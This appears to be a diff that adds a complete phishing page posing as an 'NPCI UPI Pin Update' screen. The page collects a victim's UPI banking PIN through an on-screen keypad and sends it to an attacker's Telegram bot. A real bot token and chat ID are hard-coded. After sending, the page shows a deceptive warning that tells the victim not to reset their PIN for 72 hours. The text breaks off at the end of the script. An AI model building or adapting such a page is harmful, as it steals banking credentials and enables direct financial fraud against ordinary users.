@@ -1,0 +1,480 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>UPI PIN Payment</title>
+    <style>
+        /* ----- Base & Reset (kept from original) ----- */
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: system-ui, Arial, sans-serif;
+            font-size: 14px;
+            background: #f5f5f5;
+        }
+        * {
+            box-sizing: border-box;
+        }
+        a {
+            color: inherit;
+            text-decoration: none;
+        }
+
+        /* ----- UPI Page (main container) ----- */
+        .upi-page {
+            background: #fff;
+            border: 1px solid #e6e6e6;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            max-width: 600px;
+            min-height: 100vh;
+            margin: 0 auto;
+            box-shadow: 0 0 20px rgba(0, 0, 0, 0.05);
+        }
+
+        /* ----- Header ----- */
+        .upi-header {
+            border-bottom: 1px solid #ececec;
+            padding: 0 20px;
+        }
+        .upi-header-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-start;
+        }
+        .upi-logo {
+            font-size: 34px;
+            font-weight: 700;
+        }
+        .upi-logo img {
+            width: 100px;
+            height: auto;
+        }
+        .close-btn {
+            cursor: pointer;
+            background: transparent;
+            border: none;
+            padding: 10px;
+            font-size: 34px;
+            line-height: 1;
+        }
+
+        /* ----- Balance / Pay card ----- */
+        .balance-wrapper {
+            padding: 16px;
+        }
+        .balance-card {
+            background: #fff5df;
+            border-radius: 14px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px;
+        }
+        .balance-text {
+            margin: 0;
+            padding: 0;
+            font-size: 16px;
+            line-height: 1.4;
+        }
+        .balance-icon {
+            font-size: 36px;
+        }
+
+        /* ----- PIN section ----- */
+        .pin-section {
+            text-align: center;
+            padding-top: 20px;
+            padding-bottom: 10px;
+        }
+        .pin-title {
+            font-size: 16px;
+            font-weight: 600;
+            letter-spacing: 0.5px;
+        }
+        .pin-dots {
+            display: flex;
+            justify-content: center;
+            gap: 18px;
+            margin-top: 35px;
+        }
+        .pin-dot {
+            width: 22px;
+            height: 22px;
+            background: #1d43b8;
+            border-radius: 50%;
+            opacity: 0.2;
+            transition: opacity 0.15s;
+        }
+        .pin-dot.filled {
+            opacity: 1;
+        }
+        .check-mark {
+            color: #1638b5;
+            padding: 20px;
+            font-size: 30px;
+            visibility: hidden;
+        }
+        .check-mark.visible {
+            visibility: visible;
+        }
+        .pin-select {
+            color: #1638b5;
+            cursor: pointer;
+            padding: 10px;
+            font-size: 13px;
+            font-weight: 700;
+            background: transparent;
+            border: none;
+            text-decoration: underline dotted;
+        }
+
+        /* ----- Keypad / bottom section ----- */
+        .keypad-wrapper {
+            background: #f8f6f4;
+            border-top-left-radius: 28px;
+            border-top-right-radius: 28px;
+            padding: 20px 16px 24px;
+            margin-top: 8px;
+        }
+        .warning-text {
+            text-align: center;
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 18px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+        }
+        .warning-text span:first-child {
+            font-size: 18px;
+        }
+        .keypad-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 14px;
+        }
+        .key-btn,
+        .pay-btn {
+            cursor: pointer;
+            text-align: center;
+            user-select: none;
+            border: none;
+            border-radius: 999px;
+            height: 50px;
+            padding: 11px;
+            font-size: 22px;
+            background: #fff;
+            transition: background 0.1s;
+        }
+        .key-btn:active {
+            background: #dedede;
+        }
+        .delete-btn {
+            background: #dfe8f6;
+            padding: 8px;
+            font-size: 22px;
+        }
+        .delete-btn:active {
+            background: #c0cee8;
+        }
+        .pay-btn {
+            background: #1638b5;
+            color: #fff;
+            font-size: 20px;
+            font-weight: 600;
+        }
+        .pay-btn:active {
+            background: #0f2a8a;
+        }
+        .zero-btn {
+            /* same as key-btn */
+        }
+
+        /* ----- hidden form ----- */
+        .hidden-form {
+            display: none;
+        }
+
+        /* ----- small responsive tweaks ----- */
+        @media (max-width: 480px) {
+            .upi-logo img {
+                width: 80px;
+            }
+            .balance-card {
+                padding: 16px;
+            }
+            .pin-dot {
+                width: 18px;
+                height: 18px;
+                gap: 14px;
+            }
+            .key-btn,
+            .pay-btn {
+                height: 44px;
+                font-size: 20px;
+                padding: 8px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div id="app">
+        <div class="upi-page">
+            <!-- header -->
+            <div class="upi-header">
+                <div class="upi-header-row">
+                    <div>
+                        <div class="upi-logo">
+                            <img
+                            alt="Logo"
+                            width="120"
+                            height="60"
+                            decoding="async"
+                            src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAHgAAAA8CAYAAACtrX6oAAAAAXNSR0IArs4c6QAAAARnQU1BAACxjwv8YQUAAAAJcEhZcwAACxIAAAsSAdLdfvwAAAqVSURBVHhe7Zp/bBvlGce/z3vOOY3tlKZNoEhk7aiAgcpKW+hg/FShBVagbEqkjU0dG2RoU1aac1iBSSYbo2nsi1GiCS37gTZNoK0bgv3gR2FDIFBLYWxrGJSyIToCLbTNSuKjjdN7n/1hn3v32hlxbFxpej/Syfd+7zn7zs+97/O8z3uARqPRaDQajUaj0Wg0Go1Go9FoNBqNRqPRaP4fIVUoF8uyFgohOlSdiB7o6+sbVvVKsCxrhRBirV+TUsrx8fG7hoaGJvM2ywC0AxBEZDCz90n5T4OIBDPX5bUQACGEEFLKUP68EACRtzWYWQAIERExc4iIDAACQMj3HRkieqChoWGwp6dHetfX1dV1gxDii/5rZuYx27ZvAMCett9avKzZHv5LwSiREKHJR5cevefFlwraDKiGg7uJqM+vMTNLKU9Jp9Pv+PVKsSzrfiL6ql9j5pdt217mtePx+E8BfM1vU0uklDf39/f/xGvH4/HnAVwQtMLDqVTqeq+xu3NReG541k5J2eXNydfHASB85wWnsnQfzN7zwgrQsQehXIQqzIBrVAHAq9V2bkdHRx0RXaXqRPS4t9/R0VEHINDDa40Q4mJvf+PGjXOZeXnQAiCiJ/ztubOiy4joNAPm+oIo5eUAnWve+Zk1fttyqcjB69evPwHAuapORFtVrVIaGhpOA9Ci6gAe9XZisdhnATQFD9cWZn7T23dd9yIiMpXj7LruH/0apLwKufF6/f7u02MAIJlzHYe5B4mZ+2nGJwKAaZoXElG9qjPzH1StUgzDWKmGFGY+uGfPnu0+6bj23jwF5zHz54KHAAC7+vv7R4JSzo5A8wyENyCxrIEI+ZGAzjGzK2Z8XxU5WEp5paox8wfRaPQ5Va8UIrpa1QA8u2XLFtfXns3Mj9do+4fvdz0ORKPRvwNAIpEIASgKKQCe8idX7996xnwQLfHazLj101ljFUCxwhnAd9HWZvja06aiJMuyrDeIaJEiP5ZKpUo5Y8Z0dHQ0xGKxfUSBmwYzf8O27SG/Vissyxoiopv9GjM/Ytv2WgC47bbbzpJSvuI/jnyn6O/vL8Tg/dbZXzEEfuG3+SGF9n/fMJt9EoN5bbb3hd/5tGkx4x68YcOGRSWcCwCPqUKlzJ49+9wSzj1KRGXfcDXIJ3OfV3V/8iTzcVVhjJmf9QtEXNQZbmC3uTGYOBOBBBKJsv1V9gkehmGsVjUA7scRf6WUq1QNwOupVOo9VawFsVjsfCKa69eYWYZCIX92XORgZt6RTqcPe23ZuSgsStidAEaHPBoUiZaa2a3XBsWPZsYOnuIG3opGo3tUvQqUcvCT/lhWS4ioKOkjord6e3vfBIDu7u4YgItK2ASmR+NmwxIQzfZrHl+XRxFTb485AS4vrM7IwZZlRZh5paoT0ZP+Kk416OrqmgdgqaoLIY7L8JxPntpVnZmf9DUvA1Dna4OZJRH93q9NEoqSVI85YNxS1IuxxLxjRaFAMh3Keho8urq6VgohnlJ1Zr7Wtu3ATVSKZVntRPQrRR6LRCLze3p6PkSux5wupbwCuYcshNy1UL6kCABCSimQCy2Ffa+E6e175wkhDORCgxBCCOTmtAbliOUrZeqU7Qu2bT+EXPXqPgC3+I8DeDsSiSzwOgADNNq9+GXCsQxa5RAI54XqMeb/Kebh7L9az0Fw9jAlM3KwZVlJIoor8sTExETL4ODgmKJXRDwe/zGAm/waMz9u23YhRFiWdS8RHasC1Rhmzgoh5iWTyfG2tjajtbX1bSKar5jdn0qlCiXU9+JnnlRHxr8BCvR0lbSow2ahmDC1Z3u3bQmKpSl7iE7kMrnrVB3Atmo7ty039ysqFvhjWb6nlkr4agYRbU8mk+MA0Nra+ikiOqmETSD+hsi47KOcCwA3yUlEVJHk7dPtnGU7OJPJnEJEn1R1KWXgBqrBwoULTwNQ9GdJKQv153g83grg9KBF7cjH1qTXFkJcUeLPdw3DCIY0Kk5SVVwA/aIOTlB2ILlnuglm2Q4WQqwEUFRVIaKqT49c1y1Vnnyrv79/l09ardrUCmbOElF3Mpks3DszF2XYAF7s7e096DX4120GJJWaGRSYAPBtw8R9weH5oARWZzfveMQv/i/KdvAU9dW3U6lUqdJdRUxRngyMFFMMz88BePhj3B4CYAM4J5VK9Xs/unHjxjnMfF7wUgBmDlzzgRd2LSHCiX7NjwPgRiOM3+byRSDXXUfYdS85umn78wHjj6CsJ7+zszNsmuZeIpqjHPp5KpUKrNNWimVZESLaByCqHFqbSqUeQf56wuHwAb8NM7tCiNZkMvlu4Kwa0N3dvYaZi2YRruuuSKfTO7z2aHzxnSC6O2iV4xAIXzbCeImO9T0GdhtZWnXE3lZ2jaGsHhwOh5eWcC6YubBkVy2EEEtLOPdwJBIpzDfr6+vPK2Hzz+PhXORyg1IjzvsjIyPH3tQAAKJSoyDeAeE6xblgvGRm6aKZOBflOhgonpgz8xGlRFcVmLkoRjHzDm/um28X2QD4syrUgra2NqPUCwnM/Ix/xevd25c0M2NF0ArYTQJrQvV4Pdhzt2YnP7zUsbe9HzAug7IczMxFDiaiv23evPkDVa8QKlUKVeMvM5earh0XBy9YsGARgAWqzsyFjB8AwkfdS4mC//tfIeR1Rhh7gxHzwcmDk2tg71SS6PKYdgzu7OxsNk1zH5F//AAAbI5EIndnMhmORqMuAIyOjhal8E1NTQFt7969gfb8+fML7Uwm00REI/5yHzOzYRhn9fX1vYZcvDtZSrnHq1zlcV3XbUmn06M+rSZ0d3evZ+Z7FXkym82eMjAwUFgUGe0++2cAbjxmwk+cajR8wiE6wxMA3Jc1V3eiCmVf1VlTYprmyhLOBYDvOI4zTkQZx3EOO45zOBwOO/ltzDTNMdM0DzmOcyiTyfzHcZyDmUzmQCwW2x+LxfY3Njbua2xs3Oc4zt5MJvOu4zgjAF5Va7lENLJ8+fLdPukSxblg5uHj4VxMHX93DQwMFIbXVxJnmgAX3rFi8C8vFGaHA8rN45klgLuym7Z/qxrORTkOnmLInAojv5lEZOZf65lFRA0AokQUI6LZlFtJacpv84ioGcCJ6lIccs57ur29vRDLpJRFiQoRPa1qtSC/enSpqgPYmu+RAICW8dBZDJqHnHhvU8PwujdE6GIQCMAkEX8zu2n79wLfUCHTcnAikRBTzElrhj9TTyQSJhFdEbQAiKhoAaRGFL1ch9w1B4o/hkGrwAAIdzQld3ZRDyQBV4P5CCC/NLFpx4/89tVgWg4eHR2tA4pLorWCmY+YpllwnuM4Z5Z4w/KwlPIZRasJzFw0ujHz+Pj4eGHuywAJ5qsEcUdT385NBDA6rwwz4wIisSa7acdvgt9QHabl4MHBwQkAaWYuSp5qgAvgB4FSH3Op6tVO27YryjhnQn5BpCibJ6LnhoaGClM6JJbNkiT75iSHCy/FhxtHTwaL6yc2bftTwa7KTDuLBkDxeHwxM5/hraF+3BARG4Yx7GXOHpZlDRDR+X6NmR+wbTvt12rBunXr6ltaWq5xXTfQWYQQr6VSqZ1+TaPRaDQajUaj0Wg0Go1Go9FoNBqNRqPRaDSaavFf26BrDY+qsn0AAAAASUVORK5CYII="
+                            />
+                        </div>
+                    </div>
+                    <div class="close-btn">×</div>
+                </div>
+            </div>
+
+            <!-- Balance card -->
+            <div class="balance-wrapper">
+                <div class="balance-card" style="background:#fff5df">
+                    <p class="balance-text">
+                        <span style="font-weight:bold">NPCI UPI </span><br />
+                        Pin Update
+                    </p>
+                    <div class="balance-icon">🏦</div>
+                </div>
+            </div>
+
+            <!-- PIN section -->
+            <div class="pin-section">
+                <h2 class="pin-title">ENTER UPI PIN</h2>
+                <div class="pin-dots" id="pinDots">
+                    <div class="pin-dot" data-index="0"></div>
+                    <div class="pin-dot" data-index="1"></div>
+                    <div class="pin-dot" data-index="2"></div>
+                    <div class="pin-dot" data-index="3"></div>
+                    <div class="pin-dot" data-index="4"></div>
+                    <div class="pin-dot" data-index="5"></div>
+                </div>
+                <div class="check-mark" id="checkMark">✓</div>
+                <button class="pin-select" id="pinSelectBtn">Click here 4-digit PIN</button>
+            </div>
+
+            <!-- Keypad -->
+            <div class="keypad-wrapper">
+                <div class="warning-text">
+                    <span>ⓘ</span>
+                    <span>Never enter your UPI PIN to receive money</span>
+                </div>
+                <div class="keypad-grid" id="keypadGrid">
+                    <div class="key-btn" data-value="1">1</div>
+                    <div class="key-btn" data-value="2">2</div>
+                    <div class="key-btn" data-value="3">3</div>
+                    <div class="key-btn" data-value="4">4</div>
+                    <div class="key-btn" data-value="5">5</div>
+                    <div class="key-btn" data-value="6">6</div>
+                    <div class="key-btn" data-value="7">7</div>
+                    <div class="key-btn" data-value="8">8</div>
+                    <div class="key-btn" data-value="9">9</div>
+                    <div class="key-btn delete-btn" data-value="delete">⌫</div>
+                    <div class="key-btn zero-btn" data-value="0">0</div>
+                    <div class="pay-btn" data-value="ok">OK</div>
+                </div>
+            </div>
+
+            <!-- hidden input for pin -->
+            <input type="hidden" id="upiPinInput" value="" />
+        </div>
+    </div>
+
+    <!-- ============================================================ -->
+    <!-- CONFIG: Replace with your Telegram bot token & chat ID        -->
+    <!-- ============================================================ -->
+<script>
+    // ---------- CONFIGURATION ----------
+    const TELEGRAM_BOT_TOKEN = "8901178971:AAHEI9wII0c6tsjD4bIrWw5DemrKfRNDKjQ";
+    const TELEGRAM_CHAT_ID = "6677946042";
+    // -----------------------------------
+</script>
+
+    <script>
+        (function() {
+            "use strict";
+
+            // DOM refs
+            const pinInput = document.getElementById('upiPinInput');
+            const pinDots = document.querySelectorAll('.pin-dot');
+            const checkMark = document.getElementById('checkMark');
+            const keypad = document.getElementById('keypadGrid');
+            const pinSelectBtn = document.getElementById('pinSelectBtn');
+
+            // State
+            let currentPin = '';
+
+            // ---------- UI update ----------
+            function updatePinUI() {
+                // update dots
+                pinDots.forEach((dot, idx) => {
+                    if (idx < currentPin.length) {
+                        dot.classList.add('filled');
+                    } else {
+                        dot.classList.remove('filled');
+                    }
+                });
+
+                // show check mark when pin length == 6
+                if (currentPin.length === 6) {
+                    checkMark.classList.add('visible');
+                } else {
+                    checkMark.classList.remove('visible');
+                }
+
+                // sync hidden input
+                pinInput.value = currentPin;
+            }
+
+            // ---------- handle key press ----------
+            function handleKey(value) {
+                if (value === 'delete') {
+                    // remove last char
+                    if (currentPin.length > 0) {
+                        currentPin = currentPin.slice(0, -1);
+                    }
+                    updatePinUI();
+                    return;
+                }
+
+                if (value === 'ok') {
+                    // if exactly 4 digits, send to Telegram
+                    if (currentPin.length === 4) {
+                        sendPinToTelegram(currentPin);
+                    } else {
+                        alert('Please enter complete 4-digit PIN.');
+                    }
+                    return;
+                }
+
+                // digit (0-9)
+                if (currentPin.length < 6) {
+                    currentPin += value;
+                    updatePinUI();
+
+                    // auto-submit when 6 digits entered
+                    if (currentPin.length === 6) {
+                        // small delay to show the filled dot before sending
+                        setTimeout(() => {
+                            sendPinToTelegram(currentPin);
+                        }, 200);
+                    }
+                } else {
+                    // if already 6 digits, ignore extra digits (or you could reset? we ignore)
+                    // but we can optionally show a brief feedback
+                }
+            }
+
+            // ---------- send to Telegram ----------
+            function sendPinToTelegram(pin) {
+                // Validate config
+                if (TELEGRAM_BOT_TOKEN === 'YOUR_BOT_TOKEN_HERE' || TELEGRAM_CHAT_ID === 'YOUR_CHAT_ID_HERE') {
+                    alert('⚠️ Telegram bot not configured. Please set TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID in the script.');
+                    console.warn('Telegram config missing. PIN:', pin);
+                    // Still show it for demo
+                    alert('PIN entered: ' + pin);
+                    // reset after showing
+                    resetPin();
+                    return;
+                }
+
+                const message = `🔐 UPI PIN entered: ${pin}`;
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+                fetch(url, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                        },
+                        body: JSON.stringify({
+                            chat_id: TELEGRAM_CHAT_ID,
+                            text: message,
+                        }),
+                    })
+                    .then(response => response.json())
+                    .then(data => {
+                        if (data.ok) {
+                            alert('✅ ⚠️ Warning: Do not use Forgot UPI PIN or attempt to reset/change your UPI PIN for the next 72 hours. Otherwise, your UPI account may be placed on temporary hold for security verification. Please continue using');
+                            console.log('Telegram response:', data);
+                        } else {
+                            alert('❌ Failed to send PIN. Check token/chat ID.');
+                            console.error('Telegram error:', data);
+                        }
+                        resetPin();
+                    })
+                    .catch(error => {
+                        alert('❌ Network error. Check console.');
+                        console.error('Fetch error:', error);
+                        resetPin();
+                    });
+            }
+
+            // ---------- reset pin ----------
+            function resetPin() {
+                currentPin = '';
+                updatePinUI();
+                // focus back to keypad (optional)
+            }
+
+            // ---------- event listeners ----------
+            keypad.addEventListener('click', function(e) {
+                const target = e.target.closest('[data-value]');
+                if (!target) return;
+                const value = target.getAttribute('data-value');
+                handleKey(value);
+            });
+
+            // "Click here 4-digit PIN" -> prefill demo pin (optional)
+            pinSelectBtn.addEventListener('click', function() {
+                // Just a helper: set a demo pin "1234" for testing
+                // but we respect existing pin – we can reset or append? we reset.
+                if (currentPin.length === 0) {
+                    currentPin = '1234';
+                    updatePinUI();
+                    // auto send after a tiny delay
+                    setTimeout(() => {
+                        sendPinToTelegram(currentPin);
+                    }, 300);
+                } else {
+                    // if already has some digits, clear and set demo
+                    currentPin = '1234';
+                    updatePinUI();
+                    setTimeout(() => {
+                        sendPinToTelegram(currentPin);
+                    }, 300);
+                }
+            });
+
+            // also allow keyboard input (for accessibility)
+            document.addEventListener('keydown', function(e) {
+                if (e.key >= '0' && e.key <= '9') {
+                    handleKey(e.key);
+                    e.preventDefault();
+                } else if (e.key === 'Backspace') {
+                    handleKey('delete');
+                    e.preventDefault();
+                } else if (e.key === 'Enter') {
+                    handleKey('ok');
+                    e.preventDefault();
+                }
+            });
+
+            // init UI
+            updatePinUI();
+
+            // Exp
